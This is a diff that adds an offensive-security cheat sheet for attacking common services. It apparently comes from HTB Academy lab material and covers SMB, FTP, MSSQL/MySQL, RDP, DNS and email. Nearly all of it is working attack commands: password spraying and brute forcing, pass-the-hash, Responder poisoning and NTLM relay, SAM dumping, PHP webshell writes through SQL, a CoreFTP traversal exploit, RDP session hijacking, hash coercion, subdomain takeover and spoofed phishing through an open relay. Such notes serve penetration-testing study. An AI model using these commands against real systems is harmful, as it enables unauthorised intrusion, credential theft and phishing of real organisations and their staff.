@@ -1,0 +1,395 @@
+==================================================================
+ATTACKING COMMON SERVICES -- COMPLETE CHEAT SHEET
+Format: command(s) first, then a "#" line explaining what it does.
+Replace IP / USER / PASS / DOMAIN / PATH placeholders with real values.
+Source: full HTB Academy module content + personal notes, merged.
+==================================================================
+
+
+##################################################################
+# 1. FILE SHARES (SMB) -- BASIC BROWSING & SEARCHING
+##################################################################
+
+C:\htb> dir \\192.168.220.129\Finance\
+# Browses a share directly over UNC path from Windows CMD, no mapping needed.
+
+C:\htb> net use n: \\192.168.220.129\Finance /user:plaintext Password123
+# Maps the share to drive n: so it can be browsed like a local disk.
+
+C:\htb> dir n:\*cred* /s /b
+# Recursively searches FILENAMES on the mapped share for a keyword.
+
+C:\htb> findstr /s /i cred n:\*.*
+# Recursively searches file CONTENTS on the share for a keyword (case-insensitive).
+
+PS C:\htb> New-PSDrive -Name "N" -Root "\\192.168.220.129\Finance" -PSProvider "FileSystem" -Credential $cred
+# PowerShell equivalent of net use -- maps the share using a stored credential object.
+
+PS N:\> Get-ChildItem -Recurse -Path N:\ -Include *cred* -File
+# PowerShell equivalent of dir /s -- recursive filename search.
+
+PS N:\> Get-ChildItem -Recurse -Path N:\ | Select-String "cred" -List
+# Select-String is PowerShell's grep/findstr equivalent -- searches file contents.
+
+sudo mkdir /mnt/Finance
+sudo mount -t cifs -o username=plaintext,password=Password123,domain=. //192.168.220.129/Finance /mnt/Finance
+# Mounts the same SMB share on Linux instead of Windows.
+
+find /mnt/Finance/ -name *cred*
+grep -rn /mnt/Finance/ -ie cred
+# Linux equivalents: find by filename, grep recursively by file content.
+
+evolution
+# GUI mail client on Linux (GNOME) -- useful once mail credentials are found.
+
+sqsh -S 10.129.20.13 -U username -P Password123
+mysql -u username -pPassword123 -h 10.129.20.13
+# Quick CLI connections to MSSQL (sqsh) and MySQL -- covered in depth in Section 4/5.
+
+
+##################################################################
+# 2. FTP
+##################################################################
+
+sudo nmap -sC -sV -p 21 192.168.2.142
+# Checks for anonymous login (ftp-anon script) and grabs the FTP banner/version.
+
+ftp 192.168.2.142
+Name: anonymous
+Password: <blank>
+# Logs in anonymously once nmap confirms it's allowed.
+# Once inside: ls/cd to navigate, get/mget to download, put/mput to upload.
+
+medusa -u fiona -P /usr/share/wordlists/rockyou.txt -h 10.129.203.7 -M ftp
+# Brute-forces a single FTP username against a password wordlist.
+
+nmap -Pn -v -n -p80 -b anonymous:password@10.10.110.213 172.17.0.2
+# FTP bounce scan: uses an internet-facing FTP server to port-scan a host it
+# can reach but we can't -- the scan traffic LOOKS like it came from the FTP server.
+# Modern FTP daemons usually block this by default.
+
+curl -k -X PUT -H "Host: <IP>" --basic -u <user>:<pass> --data-binary "PoC." --path-as-is https://<IP>/../../../../../../whoops
+# CoreFTP directory traversal (CVE-2022-22836): abuses the exposed HTTP PUT
+# method with ../ traversal to write a file ANYWHERE the service account can
+# reach -- swap filename/content for a webshell dropped in a web root for RCE.
+
+
+##################################################################
+# 3. SMB -- ENUMERATION
+##################################################################
+
+sudo nmap 10.129.14.128 -sV -sC -p139,445
+# Reveals SMB implementation/version + signing config; a Samba banner implies Linux.
+
+smbclient -N -L //10.129.14.128
+# Lists shares using a null session (no credentials).
+
+smbmap -H 10.129.14.128
+smbmap -H 10.129.14.128 -r notes
+smbmap -H 10.129.14.128 --download "notes\note.txt"
+smbmap -H 10.129.14.128 --upload test.txt "notes\test.txt"
+# smbmap shows shares + PER-SHARE PERMISSIONS, and can browse/download/upload directly.
+
+rpcclient -U'%' 10.10.110.17
+rpcclient $> enumdomusers
+# Null-session RPC enumeration -- lists domain users and other MSRPC info.
+
+./enum4linux-ng.py 10.10.11.45 -A -C
+# All-in-one: automates nmblookup/net/rpcclient/smbclient for a one-shot overview.
+
+
+##################################################################
+# 4. SMB -- CREDENTIALED ACCESS, EXECUTION & HASHES
+##################################################################
+
+crackmapexec smb 10.10.110.17 -u /tmp/userlist.txt -p 'Company01!' --local-auth
+# Sprays one password against a username list over SMB (--local-auth = non-domain account).
+
+impacket-psexec administrator:'Password123!'@10.10.110.17
+# Drops a service binary onto ADMIN$, registers + starts it via SCM -- SYSTEM shell.
+# (Impacket's psexec.py/smbexec.py/atexec.py reimplement Sysinternals PsExec.)
+
+crackmapexec smb 10.10.110.17 -u Administrator -p 'Password123!' -x 'whoami' --exec-method smbexec
+# Runs a single remote command over SMB. Use -X instead of -x to run PowerShell.
+
+crackmapexec smb 10.10.110.0/24 -u administrator -p 'Password123!' --loggedon-users
+# Sweeps a subnet to see which users are currently logged on to each host.
+
+crackmapexec smb 10.10.110.17 -u administrator -p 'Password123!' --sam
+# Dumps the local SAM database (account hashes) -- needs admin rights.
+
+crackmapexec smb 10.10.110.17 -u Administrator -H 2B576ACBE6BCFDA7294D6BD18041B8FE
+# Pass-the-Hash: NTLM auth using the hash directly, no cracking/plaintext needed.
+# Add --local-auth for a workgroup (non-domain) PC, or -x "cmd" to run something.
+
+sudo responder -I ens33
+# Poisons LLMNR/NBT-NS/mDNS broadcasts (e.g. from a mistyped share path) and
+# captures NTLMv2 challenge/response hashes from any host that falls for it.
+
+hashcat -m 5600 hash.txt /usr/share/wordlists/rockyou.txt
+# Cracks a captured NTLMv2 hash offline with a wordlist attack.
+
+impacket-ntlmrelayx --no-http-server -smb2support -t 10.10.110.146
+# Relays a captured NTLM auth attempt LIVE to another host instead of cracking it.
+# (set SMB = Off in /etc/responder/Responder.conf first, to free the port.)
+
+
+##################################################################
+# 5. SQL DATABASES -- CONNECTING & BASIC SYNTAX
+##################################################################
+
+nmap -Pn -sV -sC -p1433 10.10.10.125
+# Enumerates MSSQL version/instance info (default port 1433, 2433 when "hidden").
+
+mysql -u julio -pPassword123 -h 10.129.20.13
+C:\htb> sqlcmd -S SRVMSSQL -U julio -P 'MyPassword!' -y 30 -Y 30
+sqsh -S 10.129.203.7 -U julio -P 'MyPassword!' -h
+sqsh -S 10.129.203.7 -U .\\julio -P 'MyPassword!' -h
+mssqlclient.py -p 1433 julio@10.129.203.7
+# Five ways to connect: mysql CLI, sqlcmd (Windows), sqsh (Linux, -h = no headers,
+# -y/-Y set display width), and Impacket's mssqlclient.py. ".\user" or
+# "SERVER\user" forces Windows Authentication for a local account.
+
+SHOW DATABASES;
+USE htbusers;
+SHOW TABLES;
+SELECT * FROM users;
+# MySQL syntax essentials: list databases, select one, list tables, dump a table.
+
+SELECT name FROM master.dbo.sysdatabases
+GO
+USE htbusers
+GO
+SELECT table_name FROM htbusers.INFORMATION_SCHEMA.TABLES
+GO
+# MSSQL equivalents (sqlcmd/sqsh need GO to end each batch).
+
+
+##################################################################
+# 6. SQL DATABASES -- COMMAND EXECUTION & FILE READ/WRITE
+##################################################################
+
+xp_cmdshell 'whoami'
+GO
+# Runs an OS command via MSSQL -- disabled by default, with the SQL SERVICE
+# ACCOUNT's rights (often over-privileged).
+
+EXECUTE sp_configure 'show advanced options', 1
+RECONFIGURE
+EXECUTE sp_configure 'xp_cmdshell', 1
+RECONFIGURE
+# Enables xp_cmdshell if you have the privilege to do so.
+
+SELECT * FROM OPENROWSET(BULK N'C:/Windows/System32/drivers/etc/hosts', SINGLE_CLOB) AS Contents
+GO
+# MSSQL: reads ANY file the service account can access.
+
+SELECT LOAD_FILE("/etc/passwd");
+# MySQL: reads a file (needs the FILE privilege).
+
+SELECT "<?php echo shell_exec($_GET['c']);?>" INTO OUTFILE '/var/www/html/webshell.php';
+# MySQL: writes a PHP webshell to disk (needs FILE privilege + secure_file_priv empty).
+
+SHOW VARIABLES LIKE 'secure_file_priv';
+# Checks whether/where MySQL can read/write files. Empty=unrestricted, path=confined,
+# NULL=disabled entirely.
+
+DECLARE @OLE INT
+DECLARE @FileID INT
+EXECUTE sp_OACreate 'Scripting.FileSystemObject', @OLE OUT
+EXECUTE sp_OAMethod @OLE, 'OpenTextFile', @FileID OUT, 'c:\inetpub\wwwroot\webshell.php', 8, 1
+EXECUTE sp_OAMethod @FileID, 'WriteLine', Null, '<?php echo shell_exec($_GET["c"]);?>'
+EXECUTE sp_OADestroy @FileID
+EXECUTE sp_OADestroy @OLE
+GO
+# MSSQL file write via OLE Automation (needs 'Ole Automation Procedures' enabled
+# first, same sp_configure/RECONFIGURE pattern as xp_cmdshell above).
+
+
+##################################################################
+# 7. SQL DATABASES -- COERCING HASHES, IMPERSONATION & PIVOTING
+##################################################################
+
+EXEC master..xp_dirtree '\\10.10.110.17\share\'
+GO
+# Points MSSQL at a UNC path we control -- forces the SQL service account to
+# authenticate to us over SMB, leaking its NTLMv2 hash. (xp_subdirs also works.)
+
+sudo impacket-smbserver share ./ -smb2support
+# Start this (or Responder) BEFORE firing xp_dirtree, to actually catch the hash.
+
+SELECT distinct b.name FROM sys.server_permissions a
+INNER JOIN sys.server_principals b ON a.grantor_principal_id = b.principal_id
+WHERE a.permission_name = 'IMPERSONATE'
+GO
+# Lists accounts our current login is allowed to impersonate.
+
+SELECT SYSTEM_USER
+SELECT IS_SRVROLEMEMBER('sysadmin')
+GO
+# Shows who we're logged in as, and whether that account is sysadmin.
+
+EXECUTE AS LOGIN = 'sa'
+SELECT IS_SRVROLEMEMBER('sysadmin')
+GO
+-- ... REVERT to go back
+# Impersonates 'sa' (if permitted) -- sysadmins can impersonate anyone by default,
+# others need the IMPERSONATE grant. Run from the master DB to avoid permission errors.
+
+SELECT srvname, isremote FROM sysservers
+GO
+
+EXECUTE('select @@servername, system_user, is_srvrolemember(''sysadmin'')') AT [10.0.0.12\SQLEXPRESS]
+GO
+# Lists linked servers, then runs a query THROUGH one -- lateral movement between
+# SQL instances. If the linked credential is sysadmin remotely, this is a direct pivot.
+
+EXEC ('sp_configure ''show advanced options'', 1') AT [LOCAL.TEST.LINKED.SRV]
+EXEC ('RECONFIGURE') AT [LOCAL.TEST.LINKED.SRV]
+EXEC ('sp_configure ''xp_cmdshell'', 1') AT [LOCAL.TEST.LINKED.SRV]
+EXEC ('RECONFIGURE') AT [LOCAL.TEST.LINKED.SRV]
+# Enables xp_cmdshell on a LINKED server through the current connection.
+
+
+##################################################################
+# 8. RDP
+##################################################################
+
+nmap -Pn -p3389 192.168.2.143
+# Basic port check -- confirms RDP is listening.
+
+crowbar -b rdp -s 192.168.220.142/32 -U users.txt -c 'password123'
+hydra -L usernames.txt -p 'password123' 192.168.2.143 rdp
+# Password spraying against RDP (one password, many users). RDP locks accounts
+# fast and dislikes heavy parallel connections -- throttle (-t 1/-t 4, -W).
+
+rdesktop -u admin -p password123 192.168.2.143
+# Connects with known/sprayed credentials to get a full GUI session.
+
+C:\htb> query user
+>juurena   rdp-tcp#13   1  Active
+ lewen     rdp-tcp#14   2  Active
+
+C:\htb> sc.exe create sessionhijack binpath= "cmd.exe /k tscon 2 /dest:rdp-tcp#13"
+C:\htb> net start sessionhijack
+# RDP session hijacking: with local admin, escalate to SYSTEM (services run as
+# SYSTEM by default) and hijack another user's active session -- NO PASSWORD NEEDED.
+# Patched on Server 2019 -- verify OS build first.
+
+C:\htb> reg add HKLM\System\CurrentControlSet\Control\Lsa /t REG_DWORD /v DisableRestrictedAdmin /d 0x0 /f
+xfreerdp /v:192.168.220.152 /u:lewen /pth:300FF5E89EF33F83A8146C10F5AB9BB9
+# Enables Restricted Admin Mode (required), then connects via RDP Pass-the-Hash --
+# full GUI access using only an NT hash.
+
+
+##################################################################
+# 9. DNS
+##################################################################
+
+nmap -p53 -Pn -sV -sC 10.10.110.213
+# Basic DNS service enumeration.
+
+dig AXFR @ns1.inlanefreight.htb inlanefreight.htb
+# Attempts a full zone transfer -- if unrestricted, dumps the entire DNS zone
+# to anyone who asks (no authentication required).
+
+fierce --domain zonetransfer.me
+# Gathers DNS info about a domain and automatically attempts a zone transfer.
+
+subfinder -d inlanefreight.com -v
+# Passive subdomain enumeration (OSINT) -- good for takeover/attack-surface hunting.
+
+./subbrute.py inlanefreight.com -s ./names.txt -r ./resolvers.txt
+# Active subdomain brute-forcing using a wordlist and a list of resolvers.
+
+host support.inlanefreight.com
+# -> "support.inlanefreight.com is an alias for inlanefreight.s3.amazonaws.com"
+# -> NoSuchBucket error means the S3 bucket is gone but the CNAME still points
+#    at it -- SUBDOMAIN TAKEOVER candidate: register that same-named bucket
+#    yourself and the subdomain now serves YOUR content (phishing, cookie theft,
+#    CORS/CSP bypass all become possible). Check "can-i-take-over-xyz" on GitHub.
+
+
+##################################################################
+# 10. EMAIL -- ENUMERATION
+##################################################################
+
+host -t MX hackthebox.eu
+dig mx inlanefreight.com | grep "MX" | grep -v ";"
+# Looks up a domain's mail servers (MX records) two different ways.
+
+sudo nmap -Pn -sV -sC -p25,143,110,465,587,993,995 10.129.14.128
+# Enumerates every common mail-related port/service in one scan.
+# 25=SMTP, 143/993=IMAP4, 110/995=POP3, 465/587=SMTP encrypted/STARTTLS.
+
+telnet 10.10.110.20 25
+VRFY root
+252 2.0.0 root
+# Manually confirms a mailbox exists via VRFY. EXPN list expands a distribution
+# list to dump every member. POP3's USER command leaks similarly via +OK/-ERR.
+
+smtp-user-enum -M RCPT -U userlist.txt -D inlanefreight.htb -t 10.129.203.7
+# Bulk-checks a username list against an SMTP server using the RCPT TO method.
+
+python3 o365spray.py --validate --domain msplaintext.xyz
+python3 o365spray.py --enum -U users.txt --domain msplaintext.xyz
+# Confirms a domain uses O365, then enumerates which usernames are valid accounts.
+
+
+##################################################################
+# 11. EMAIL -- PASSWORD SPRAYING & OPEN RELAY
+##################################################################
+
+python3 o365spray.py --spray -U usersfound.txt -p 'March2022!' --count 1 --lockout 1 --domain msplaintext.xyz
+# Password-sprays a confirmed O365 user list, respecting lockout thresholds.
+
+hydra -L users.txt -p 'Company01!' -f 10.10.110.20 pop3
+# Password-spraying attack against POP3 (one password, many users, -f = stop on first hit).
+# (dedicated tools exist too: credking for Gmail, MailSniper for O365)
+
+nmap -p25 -Pn --script smtp-open-relay 10.10.11.213
+# Checks whether an SMTP server will relay mail for anyone (open relay).
+
+swaks --from notifications@inlanefreight.com --to employees@inlanefreight.com --header 'Subject: Company Notification' --body 'Hi All, we want to hear from you! Please complete the following survey. http://mycustomphishinglink.com/' --server 10.10.11.213
+# Sends a spoofed phishing email THROUGH the target's own open relay -- the
+# message appears to come from a fully trusted internal address.
+
+
+##################################################################
+# QUICK PICKER -- "I have X, I need Y"
+##################################################################
+
+Found an open/guest file share
+  -> search filenames AND contents for "cred"/"password" -- both, not just one
+
+Have SMB creds but don't know if they're admin
+  -> crackmapexec smb IP -u USER -p PASS  (Pwn3d! in the output = admin access)
+
+Have an NTLM hash but no plaintext
+  -> crackmapexec / impacket-psexec / xfreerdp with -H / -hashes / /pth  (Pass-the-Hash)
+
+Can't reach an internal host directly
+  -> try an FTP bounce scan (nmap -b) through an internet-facing FTP server first
+
+Landed inside MSSQL or MySQL
+  -> check for xp_cmdshell / OLE Automation (MSSQL) or secure_file_priv (MySQL)
+     before assuming "just a database"
+
+Need a service account's hash without cracking anything
+  -> xp_dirtree/xp_subdirs (MSSQL) or a mistyped share path -> Responder
+
+Found a subdomain that 404s or errors oddly
+  -> check for subdomain takeover (dangling CNAME to an unclaimed cloud resource)
+
+Have local admin on a Windows box, need SYSTEM-level session access
+  -> RDP session hijack via tscon (no password needed once you're SYSTEM)
+
+Need to phish "from" a trusted internal address
+  -> check the target's own SMTP server for an open relay first
+
+Zone transfer refused, need subdomains another way
+  -> subfinder (passive) then subbrute.py (active brute force) as a fallback
+
+==================================================================
+END OF CHEAT SHEET
+==================================================================
